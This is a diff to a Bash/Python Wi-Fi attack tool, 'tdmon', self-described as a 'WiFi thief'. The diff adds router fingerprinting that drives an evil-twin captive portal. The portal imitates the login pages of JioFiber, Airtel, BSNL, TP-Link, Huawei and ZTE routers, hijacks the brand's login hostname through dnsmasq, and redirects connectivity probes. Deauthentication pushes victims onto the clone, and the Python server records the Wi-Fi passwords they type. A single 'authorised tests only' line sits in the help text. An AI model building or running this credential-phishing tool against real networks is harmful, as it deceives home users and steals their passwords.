@@ -14,6 +14,29 @@
 set -u
 
 # ----------------------------------------------------------------------------
+# Version  (1.<total git commits>; install.sh stamps a copy for non-git installs)
+# ----------------------------------------------------------------------------
+TDMON_VERSION_FALLBACK="1.0"
+tdmon_resolve_version() {
+  [[ -n "${TDMON_VERSION:-}" ]] && { printf '%s' "$TDMON_VERSION"; return; }
+  local src dir n v
+  src="${BASH_SOURCE[0]:-$0}"
+  [[ -e "$src" ]] && src="$(readlink -f "$src" 2>/dev/null || printf '%s' "$src")"
+  dir="$(cd "$(dirname "$src")" 2>/dev/null && pwd)"
+  if [[ -n "${dir:-}" ]] && command -v git >/dev/null 2>&1 \
+     && git -C "$dir" rev-parse --git-dir >/dev/null 2>&1; then
+    n="$(git -C "$dir" rev-list --count HEAD 2>/dev/null || true)"
+    if [[ "$n" =~ ^[0-9]+$ ]]; then printf '1.%s' "$n"; return; fi
+  fi
+  if [[ -r /usr/share/tdmon/VERSION ]]; then
+    v="$(tr -d '[:space:]' < /usr/share/tdmon/VERSION 2>/dev/null)"
+    [[ "$v" =~ ^1\.[0-9]+$ ]] && { printf '%s' "$v"; return; }
+  fi
+  printf '%s' "$TDMON_VERSION_FALLBACK"
+}
+TDMON_VERSION="$(tdmon_resolve_version)"
+
+# ----------------------------------------------------------------------------
 # Look & feel
 # ----------------------------------------------------------------------------
 if [[ -t 1 ]]; then
@@ -27,7 +50,7 @@ fi
 
 show_help() {
 cat <<EOF
-${BOLD}tdmon${RESET} — the friendly neighbourhood WiFi thief
+${BOLD}tdmon${RESET} v${TDMON_VERSION} — the friendly neighbourhood WiFi thief
 A guided WPA/WPA2 handshake capture & audit tool for Kali Linux.
 
 ${BOLD}USAGE${RESET}
@@ -35,6 +58,7 @@ ${BOLD}USAGE${RESET}
 
 ${BOLD}OPTIONS${RESET}
   -h, --help        Show this help and exit.
+  -V, --version     Show the version and exit.
   --banner N        Force startup banner N (1-6) instead of a random one.
                       1 Block Bandit   2 Wanted Poster   3 Kerala Kasavu
                       4 Slim Hacker    5 Slant 3D        6 Loot Bag
@@ -69,7 +93,10 @@ ${BOLD}WHAT IT DOES (Scan & attack, step by step)${RESET}
        4) Evil twin       - clones the target's SSID on your single card,
                             deauths its clients toward the clone, and shows a
                             fake "router update" page that asks for the Wi-Fi
-                            password. Needs dnsmasq + python3. Harassed
+                            password. The page mimics the router brand it can
+                            fingerprint (TP-Link/Jio/Airtel/BSNL/Huawei/ZTE)
+                            and opens at that brand's login host, then falls
+                            back to TP-Link. Needs dnsmasq + python3. Harassed
                             clients sometimes type the real password in.
                             For authorised tests only.
   5. ${BOLD}Deauth target${RESET} - you choose who gets kicked:
@@ -118,6 +145,7 @@ EOF
 
 case "${1:-}" in
   -h|--help) show_help; exit 0 ;;
+  -V|--version) printf 'tdmon %s\n' "$TDMON_VERSION"; exit 0 ;;
 esac
 
 # --banner N  forces a specific startup banner (1..6); otherwise random.
@@ -139,6 +167,7 @@ SCAN_STOP=0
 DEAUTH_STOP=0
 TARGET_CLIENT=""   # empty = blanket/broadcast deauth; otherwise a client MAC
 T_BSSID=""; T_CH=""; T_ESSID=""; T_CL=""
+T_VENDOR=""; T_BRAND=""; T_MODEL=""   # router fingerprint for the fake portal
 
 # Evil twin (single card) runtime state
 ET_AP_PID=""; ET_DNS_PID=""; ET_WEB_PID=""; ET_DEAUTH_PID=""
@@ -215,6 +244,7 @@ ok()    { printf '%s[+]%s %s\n' "$GREEN" "$RESET" "$*"; }
 warn()  { printf '%s[!]%s %s\n' "$YELLOW" "$RESET" "$*"; }
 err()   { printf '%s[x]%s %s\n' "$RED" "$RESET" "$*" >&2; }
 rule()  { printf '%s' "$GREY"; printf '%.0s─' $(seq 1 "${1:-74}"); printf '%s\n' "$RESET"; }
+trim()  { local s="$1"; s="${s#"${s%%[![:space:]]*}"}"; s="${s%"${s##*[![:space:]]}"}"; printf '%s' "$s"; }
 
 # Ask the user to name a capture. $1 = default base name (no dir / no extension).
 # ENTER keeps the default. Input is sanitised to safe filename chars.
@@ -322,7 +352,7 @@ logo() {
     BANNER_CHOICE=$(( (RANDOM % 6) + 1 ))
   fi
   draw_banner "$BANNER_CHOICE"
-  echo
+  printf '   %stdmon v%s%s\n\n' "$DIM" "$TDMON_VERSION" "$RESET"
 }
 
 # dBm -> fixed-width signal bar
@@ -1050,6 +1080,130 @@ et_clients() {
   if (( leases > assoc )); then printf '%s' "$leases"; else printf '%s' "$assoc"; fi
 }
 
+# ----------------------------------------------------------------------------
+# Router fingerprinting (make/model for the fake portal)
+# ----------------------------------------------------------------------------
+oui_vendor() {
+  local mac="${1//:/}"; mac="${mac:0:6}"; mac="${mac^^}"
+  [[ "$mac" =~ ^[0-9A-F]{6}$ ]] || return 0
+  local first=$((16#${mac:0:2}))
+  (( first & 2 )) && return 0   # locally administered -> OUI is meaningless
+  local db v
+  for db in /usr/share/nmap/nmap-mac-prefixes /usr/share/ieee-data/oui.txt; do
+    [[ -r "$db" ]] || continue
+    if [[ "$db" == *nmap-mac-prefixes ]]; then
+      v="$(awk -v p="$mac" 'toupper($1)==p { $1=""; sub(/^[ \t]+/,""); print; exit }' "$db")"
+    else
+      v="$(awk -v p="$mac" 'index($0,"(hex)")==0{next} {x=$1; gsub(/-/,"",x); if (toupper(x)==p){ l=$0; sub(/^.*\(hex\)[ \t]*/,"",l); print l; exit }}' "$db")"
+    fi
+    [[ -n "$v" ]] && { printf '%s' "$v"; return 0; }
+  done
+  return 0
+}
+
+brand_key() {
+  local s="${1,,}"
+  case "$s" in
+    *jio*) printf 'jio' ;;
+    *airtel*|*xstream*) printf 'airtel' ;;
+    *bsnl*|*bharat*) printf 'bsnl' ;;
+    *tp-link*|*tplink*|*archer*) printf 'tplink' ;;
+    *huawei*|*hg[0-9]*) printf 'huawei' ;;
+    *zte*|*zxhn*) printf 'zte' ;;
+    *) return 1 ;;
+  esac
+}
+
+essid_brand() { brand_key "$1"; }
+
+essid_model() {
+  local e="$1" m=""
+  m="$(grep -oEi 'archer[ _-]?[a-z0-9]+' <<<"$e" | head -n1)"
+  [[ -z "$m" ]] && m="$(grep -oEi 'hg[0-9]{4}[a-z0-9]*' <<<"$e" | head -n1)"
+  [[ -z "$m" ]] && m="$(grep -oEi 'zxhn[ _-]?[a-z0-9]+' <<<"$e" | head -n1)"
+  [[ -z "$m" ]] && m="$(grep -oEi 'dir[-_ ]?[0-9]{3,4}' <<<"$e" | head -n1)"
+  printf '%s' "$m"
+}
+
+json_field() {   # $1 = key, $2 = one-line JSON
+  sed -n "s/.*\"$1\"[[:space:]]*:[[:space:]]*\"\([^\"]*\)\".*/\1/p" <<<"$2" | head -n1
+}
+
+wps_fingerprint() {
+  WPS_MANUF=""; WPS_MODEL=""; WPS_MODELNO=""; WPS_DEVICE=""
+  local cap="" line
+  cap="$(ls -t "$WORK"/handshake-*.cap "$WORK"/wpsfp-*.cap 2>/dev/null | head -n1)"
+  if [[ -z "$cap" && -n "${MON:-}" && "$T_CH" =~ ^[0-9]+$ ]]; then
+    info "Fingerprinting the router (WPS/beacon capture, ~10s)..."
+    rm -f "$WORK"/wpsfp-*.cap 2>/dev/null
+    timeout -s INT -k 2 10 airodump-ng -c "$T_CH" --bssid "$T_BSSID" \
+      -w "$WORK/wpsfp" --output-format pcap "$MON" </dev/null >/dev/null 2>&1
+    cap="$(ls -t "$WORK"/wpsfp-*.cap 2>/dev/null | head -n1)"
+  fi
+  [[ -n "$cap" && -f "$cap" ]] || return 0
+
+  if command -v wash >/dev/null 2>&1; then
+    line="$(timeout 30 wash -f "$cap" -j 2>/dev/null | grep -iF "$T_BSSID" | head -n1)"
+    if [[ -n "$line" ]]; then
+      WPS_MANUF="$(json_field wps_manufacturer "$line")"
+      WPS_MODEL="$(json_field wps_model_name "$line")"
+      WPS_MODELNO="$(json_field wps_model_number "$line")"
+      WPS_DEVICE="$(json_field wps_device_name "$line")"
+    fi
+  fi
+  if [[ -z "$WPS_MANUF$WPS_MODEL$WPS_DEVICE" ]] && command -v tshark >/dev/null 2>&1; then
+    line="$(tshark -r "$cap" -Y "wps && wlan.bssid==$T_BSSID" -T fields \
+      -e wps.manufacturer -e wps.model_name -e wps.model_number -e wps.device_name \
+      2>/dev/null | grep -vE '^[[:space:]]*$' | head -n1)"
+    if [[ -n "$line" ]]; then
+      IFS=$'\t' read -r WPS_MANUF WPS_MODEL WPS_MODELNO WPS_DEVICE <<<"$line"
+    fi
+  fi
+  WPS_MANUF="$(trim "$WPS_MANUF")"; WPS_MODEL="$(trim "$WPS_MODEL")"
+  WPS_MODELNO="$(trim "$WPS_MODELNO")"; WPS_DEVICE="$(trim "$WPS_DEVICE")"
+  [[ "$WPS_MANUF" == "-" ]] && WPS_MANUF=""
+  [[ "$WPS_MODEL" == "-" ]] && WPS_MODEL=""
+}
+
+fingerprint_target() {
+  T_VENDOR=""; T_BRAND=""; T_MODEL=""
+  local key="" model=""
+  wps_fingerprint
+  if [[ -n "$WPS_MANUF$WPS_MODEL$WPS_DEVICE" ]]; then
+    key="$(brand_key "$WPS_MANUF $WPS_MODEL $WPS_DEVICE" || true)"
+    model="$WPS_MODEL"; [[ -z "$model" ]] && model="$WPS_DEVICE"
+    [[ -z "$model" ]] && model="$WPS_MODELNO"
+  fi
+  if [[ -z "$key" ]]; then
+    key="$(essid_brand "$T_ESSID" || true)"
+    [[ -z "$model" ]] && model="$(essid_model "$T_ESSID")"
+  fi
+  if [[ -z "$key" ]]; then
+    local v; v="$(oui_vendor "$T_BSSID")"
+    T_VENDOR="$v"
+    key="$(brand_key "$v" || true)"
+  fi
+  [[ -z "$key" ]] && key="tplink"
+  [[ -z "$T_VENDOR" ]] && T_VENDOR="$WPS_MANUF"
+  T_BRAND="$key"
+  T_MODEL="$(trim "$model")"
+  return 0
+}
+
+brand_label() {
+  case "${1:-tplink}" in
+    jio) echo "JioFiber" ;; airtel) echo "Airtel" ;; bsnl) echo "BSNL" ;;
+    huawei) echo "Huawei" ;; zte) echo "ZTE" ;; *) echo "TP-Link" ;;
+  esac
+}
+
+brand_host() {
+  case "${1:-tplink}" in
+    jio) echo "jiofiber.lan" ;; airtel) echo "airtel.lan" ;; bsnl) echo "bsnl.lan" ;;
+    huawei) echo "huaweiwifi.lan" ;; zte) echo "zte.lan" ;; *) echo "tplinkwifi.net" ;;
+  esac
+}
+
 # Background deauth loop. Brief bursts so the single radio can keep beaconing;
 # a flag file (checked each pass) lets the parent stop us even though a
 # backgrounded bash function runs in its own subshell with copied variables.
@@ -1125,6 +1279,14 @@ BOX
     [[ -z "$T_ESSID" ]] && { warn "No name, no twin."; sleep 1; return; }
   fi
 
+  info "Sizing up the modem so the login page matches..."
+  fingerprint_target
+  if [[ -n "$T_MODEL" ]]; then
+    ok "Portal persona: $(brand_label "$T_BRAND") · $T_MODEL  →  http://$(brand_host "$T_BRAND")/"
+  else
+    ok "Portal persona: $(brand_label "$T_BRAND")${T_VENDOR:+ ($T_VENDOR)}  →  http://$(brand_host "$T_BRAND")/"
+  fi
+
   ET_CREDS="$WORK/evil_twin_creds.tsv"
   ET_STOPFLAG="$WORK/et.stop"
   rm -f "$ET_CREDS" "$ET_STOPFLAG" "$WORK/et_deauth.log" "$WORK/et.rounds" \
@@ -1167,6 +1329,7 @@ dhcp-option=3,$ET_AP_ADDR
 dhcp-option=6,$ET_AP_ADDR
 dhcp-leasefile=$WORK/et.leases
 address=/#/$ET_AP_ADDR
+address=/$(brand_host "$T_BRAND")/$ET_AP_ADDR
 no-resolv
 no-hosts
 user=root
@@ -1189,59 +1352,113 @@ EOF
 #!/usr/bin/env python3
 import sys, html, datetime, urllib.parse
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from string import Template
 
 BIND = sys.argv[1] if len(sys.argv) > 1 else "192.168.66.1"
 PORT = int(sys.argv[2]) if len(sys.argv) > 2 else 80
 LOG  = sys.argv[3] if len(sys.argv) > 3 else "/tmp/creds.tsv"
 SSID = sys.argv[4] if len(sys.argv) > 4 else "WiFi"
+BRAND = (sys.argv[5] if len(sys.argv) > 5 else "tplink").strip().lower()
+MODEL = (sys.argv[6] if len(sys.argv) > 6 else "").strip()
 
-STYLE = """
-  :root{color-scheme:dark}
+BRANDS = {
+  "jio": dict(host="jiofiber.lan", label="JioFiber", mark="Jio", tag="JioFiber router",
+              heading="JioFiber Wi-Fi Update", field="Wi-Fi password", button="Connect",
+              foot="JioFiber Router &middot; Firmware 2.4.1",
+              bg="#06152f", card="#0b2347", fg="#eef4ff", muted="#9db4d8",
+              line="#1c3b6b", accent="#0a5cff", accent2="#003bb3",
+              field_bg="#081b36", field_fg="#eef4ff"),
+  "airtel": dict(host="airtel.lan", label="Airtel", mark="airtel", tag="Airtel Xstream",
+              heading="Airtel Wi-Fi Update", field="Wi-Fi password", button="Connect",
+              foot="Airtel Xstream Router &middot; Firmware 2.4.1",
+              bg="#f7f7f7", card="#ffffff", fg="#1a1a1a", muted="#666666",
+              line="#e4e4e4", accent="#e40000", accent2="#b30000",
+              field_bg="#fafafa", field_fg="#1a1a1a"),
+  "bsnl": dict(host="bsnl.lan", label="BSNL", mark="BSNL", tag="Bharat Fiber",
+              heading="BSNL Bharat Fiber", field="Wi-Fi password", button="Connect",
+              foot="BSNL Bharat Fiber &middot; Firmware 2.4.1",
+              bg="#eef4fb", card="#ffffff", fg="#10233f", muted="#5b708c",
+              line="#d6e2f2", accent="#0b4ea2", accent2="#083b7a",
+              field_bg="#f7fafc", field_fg="#10233f"),
+  "tplink": dict(host="tplinkwifi.net", label="TP-Link", mark="tp-link", tag="Router login",
+              heading="Wi-Fi Security Update", field="Wi-Fi password", button="Reconnect",
+              foot="TP-Link Router &middot; Firmware 2.4.1",
+              bg="#f2f7f8", card="#ffffff", fg="#1b2b33", muted="#5f6f77",
+              line="#d9e6ea", accent="#0aa5b4", accent2="#067985",
+              field_bg="#f7fbfc", field_fg="#10202a"),
+  "huawei": dict(host="huaweiwifi.lan", label="Huawei", mark="HUAWEI", tag="Router",
+              heading="Huawei Router Update", field="Wi-Fi password", button="Connect",
+              foot="Huawei Router &middot; Firmware 2.4.1",
+              bg="#f7f7f7", card="#ffffff", fg="#222222", muted="#666666",
+              line="#e2e2e2", accent="#d71920", accent2="#a30f14",
+              field_bg="#fafafa", field_fg="#222222"),
+  "zte": dict(host="zte.lan", label="ZTE", mark="ZTE", tag="Router",
+              heading="ZTE Router Update", field="Wi-Fi password", button="Connect",
+              foot="ZTE Router &middot; Firmware 2.4.1",
+              bg="#eef4fb", card="#ffffff", fg="#152a4a", muted="#5b708c",
+              line="#d5e3f4", accent="#0a58a6", accent2="#073f78",
+              field_bg="#f7fafc", field_fg="#152a4a"),
+}
+B = BRANDS.get(BRAND, BRANDS["tplink"])
+HOST = B["host"]
+
+PROBES = {"/generate_204", "/gen_204", "/hotspot-detect.html", "/library/test/success.html",
+          "/connecttest.txt", "/ncsi.txt", "/canonical.html", "/success.txt"}
+
+CSS = Template("""
+  :root{color-scheme:light dark}
   *{box-sizing:border-box}
   body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;
        font-family:-apple-system,Segoe UI,Roboto,Helvetica,Arial,sans-serif;
-       background:radial-gradient(circle at 20% 0%,#16324a,#0b1620 60%);color:#e8f1f8;padding:20px}
-  .card{width:min(92vw,420px);background:#101f2c;border:1px solid #23415a;border-radius:16px;
-        padding:28px 26px;box-shadow:0 24px 60px rgba(0,0,0,.45)}
-  .ico{width:52px;height:52px;border-radius:14px;display:flex;align-items:center;justify-content:center;
-       background:#0e2a3d;border:1px solid #2d5573;font-size:24px;margin-bottom:16px}
-  h1{font-size:20px;margin:0 0 8px}
-  p{line-height:1.5;color:#a9c2d4;font-size:14px;margin:0 0 18px}
-  .ssid{display:inline-block;padding:2px 8px;border-radius:6px;background:#0b2233;
-        border:1px solid #294b66;color:#dff2ff;font-weight:600}
-  label{display:block;font-size:12px;letter-spacing:.04em;text-transform:uppercase;color:#8fb0c7;margin-bottom:7px}
-  input{width:100%;padding:13px 14px;border-radius:10px;border:1px solid #2b4d68;
-        background:#0a1a26;color:#eaf6ff;font-size:16px;outline:none}
-  input:focus{border-color:#4d9ed6;box-shadow:0 0 0 3px rgba(77,158,214,.18)}
+       background:$bg;color:$fg;padding:20px}
+  .card{width:min(92vw,420px);background:$card;border:1px solid $line;border-radius:16px;
+        padding:28px 26px;box-shadow:0 20px 50px rgba(0,0,0,.18)}
+  .mark{font-size:30px;font-weight:800;letter-spacing:-.02em;color:$accent;margin-bottom:4px}
+  .mark small{display:block;font-size:11px;font-weight:600;letter-spacing:.14em;
+              text-transform:uppercase;color:$muted;margin-top:6px}
+  h1{font-size:20px;margin:14px 0 8px}
+  p{line-height:1.5;color:$muted;font-size:14px;margin:0 0 18px}
+  .ssid{display:inline-block;padding:2px 8px;border-radius:6px;background:$field_bg;
+        border:1px solid $line;color:$fg;font-weight:600}
+  .model{font-size:12px;color:$muted;margin:-10px 0 16px}
+  label{display:block;font-size:12px;letter-spacing:.04em;text-transform:uppercase;color:$muted;margin-bottom:7px}
+  input{width:100%;padding:13px 14px;border-radius:10px;border:1px solid $line;
+        background:$field_bg;color:$field_fg;font-size:16px;outline:none}
+  input:focus{border-color:$accent;box-shadow:0 0 0 3px rgba(0,0,0,.08)}
   button{width:100%;margin-top:16px;padding:13px;border:0;border-radius:10px;cursor:pointer;
-         background:linear-gradient(180deg,#2f9be0,#1d74b0);color:#fff;font-size:15px;font-weight:700}
-  .foot{margin-top:16px;font-size:11px;color:#6f8fa6;text-align:center}
-"""
+         background:linear-gradient(180deg,$accent,$accent2);color:#fff;font-size:15px;font-weight:700}
+  .foot{margin-top:16px;font-size:11px;color:$muted;text-align:center}
+""")
 
-PAGE = """<!doctype html><html lang="en"><head><meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Wi-Fi Security Update</title><style>%s</style></head><body>
-<div class="card">
-  <div class="ico">&#128274;</div>
-  <h1>Wi-Fi Security Update</h1>
-  <p>Your router installed a security update and needs to verify the Wi-Fi password for
-     <span class="ssid">%s</span> before devices can reconnect.</p>
+def render(ok=False):
+    css = CSS.substitute(**B)
+    model = f'<div class="model">{html.escape(MODEL)}</div>' if MODEL else ""
+    if ok:
+        body = f"""<h1>Connection restored</h1>
+  <p>The password for <span class="ssid">{html.escape(SSID)}</span> was verified.
+     This window can be closed.</p>
+  {model}"""
+        title = B["label"]
+    else:
+        body = f"""<h1>{html.escape(B['heading'])}</h1>
+  <p>Your {html.escape(B['label'])} router needs to verify the Wi-Fi password for
+     <span class="ssid">{html.escape(SSID)}</span> before devices can reconnect.</p>
+  {model}
   <form method="post" action="/login" autocomplete="off">
-    <label for="p">Wi-Fi password</label>
-    <input id="p" name="wifi_password" type="password" placeholder="Enter Wi-Fi password" required autofocus>
-    <button type="submit">Reconnect to the internet</button>
-  </form>
-  <div class="foot">Router firmware 2.4.1 &middot; Secure reconnect</div>
-</div></body></html>""" % (STYLE, html.escape(SSID))
-
-OKPAGE = """<!doctype html><html lang="en"><head><meta charset="utf-8">
+    <label for="p">{html.escape(B['field'])}</label>
+    <input id="p" name="wifi_password" type="password" placeholder="Enter {html.escape(B['field'])}" required autofocus>
+    <button type="submit">{html.escape(B['button'])}</button>
+  </form>"""
+        title = B["heading"]
+    return f"""<!doctype html><html lang="en"><head><meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Connection restored</title><style>%s</style></head><body>
+<meta name="theme-color" content="{html.escape(B['accent'])}">
+<title>{html.escape(title)}</title><style>{css}</style></head><body>
 <div class="card">
-  <div class="ico">&#10004;</div>
-  <h1>Connection restored</h1>
-  <p>The password for <span class="ssid">%s</span> was verified. This window can be closed.</p>
-</div></body></html>""" % (STYLE, html.escape(SSID))
+  <div class="mark">{html.escape(B['mark'])}<small>{html.escape(B['tag'])}</small></div>
+  {body}
+  <div class="foot">{B['foot']}</div>
+</div></body></html>"""
 
 class Handler(BaseHTTPRequestHandler):
     def log_message(self, *args):
@@ -1256,8 +1473,31 @@ class Handler(BaseHTTPRequestHandler):
         self.end_headers()
         self.wfile.write(data)
 
+    def _host(self):
+        h = (self.headers.get("Host") or "").strip().lower()
+        if h.startswith("["):
+            return h.split("]", 1)[0] + "]"
+        return h.split(":", 1)[0]
+
+    def _redirect(self):
+        self.send_response(302)
+        self.send_header("Location", f"http://{HOST}/")
+        self.send_header("Cache-Control", "no-store")
+        self.send_header("Content-Length", "0")
+        self.end_headers()
+
     def do_GET(self):
-        self._send(200, PAGE)
+        path = urllib.parse.urlsplit(self.path).path
+        host = self._host()
+        if path == "/favicon.ico":
+            self.send_response(204)
+            self.send_header("Cache-Control", "no-store")
+            self.end_headers()
+            return
+        if path in PROBES or (host and host not in (HOST, BIND)):
+            self._redirect()
+            return
+        self._send(200, render(False))
 
     def do_POST(self):
         try:
@@ -1275,16 +1515,16 @@ class Handler(BaseHTTPRequestHandler):
                     pw.replace("\t", " ").replace("\n", " ").strip(),
                     (self.headers.get("User-Agent") or "").replace("\t", " ").replace("\n", " "),
                 ]) + "\n")
-            self._send(200, OKPAGE)
+            self._send(200, render(True))
         else:
-            self._send(400, PAGE)
+            self._send(400, render(False))
 
 if __name__ == "__main__":
     ThreadingHTTPServer((BIND, PORT), Handler).serve_forever()
 PYEOF
 
   python3 -u "$WORK/portal.py" "$ET_AP_ADDR" 80 "$ET_CREDS" "$T_ESSID" \
-          </dev/null >"$WORK/portal.log" 2>&1 &
+          "$T_BRAND" "$T_MODEL" </dev/null >"$WORK/portal.log" 2>&1 &
   ET_WEB_PID=$!
   sleep 1
   if ! kill -0 "$ET_WEB_PID" 2>/dev/null; then
@@ -1318,10 +1558,13 @@ PYEOF
     ok "EVIL TWIN LIVE  —  $T_ESSID"
     printf '      Twin     : %s%s%s   channel %s   iface %s   %s(open network)%s\n' \
       "$BOLD" "$T_ESSID" "$RESET" "$T_CH" "$ET_IFACE" "$GREY" "$RESET"
+    printf '      Login    : %shttp://%s/%s   %s%s%s\n' \
+      "$BOLD" "$(brand_host "$T_BRAND")" "$RESET" \
+      "$GREY" "$(brand_label "$T_BRAND")${T_MODEL:+ · $T_MODEL}" "$RESET"
     printf '      Uptime   : %s%ss%s   clients on twin: %s%s%s   deauth rounds: %s%s%s\n' \
       "$BOLD" "$(( $(date +%s) - start ))" "$RESET" \
       "$GREEN$BOLD" "${cl:-0}" "$RESET" "$BOLD" "${rounds:-0}" "$RESET"
-    printf '      Last ACK : %s%s%s   portal: http://%s\n' "$GREEN$BOLD" "$acks" "$RESET" "$ET_AP_ADDR"
+    printf '      Last ACK : %s%s%s   portal: http://%s/\n' "$GREEN$BOLD" "$acks" "$RESET" "$(brand_host "$T_BRAND")"
     if (( total > 0 )); then
       printf '      Password : %s%s%s   %s(from %s at %s · %d capture(s))%s\n' \
         "$GREEN$BOLD" "$lg_pw" "$RESET" "$GREY" "$lg_ip" "$lg_ts" "$total" "$RESET"
@@ -1369,7 +1612,7 @@ BOX
   ╚═══════════════════════════════════════════════════════════╝
 BOX
     printf '%s' "$RESET"
-    printf '      Network : %s\n' "$T_ESSID"
+    printf '      Network : %s   %s%s%s\n' "$T_ESSID" "$GREY" "$(brand_label "$T_BRAND")${T_MODEL:+ · $T_MODEL}" "$RESET"
     while IFS=$'\t' read -r lg_ts lg_ip lg_pw _; do
       [[ -z "$lg_pw" ]] && continue
       printf '      %s  %-15s  %s%s%s\n' "$lg_ts" "$lg_ip" "$GREEN$BOLD" "$lg_pw" "$RESET"
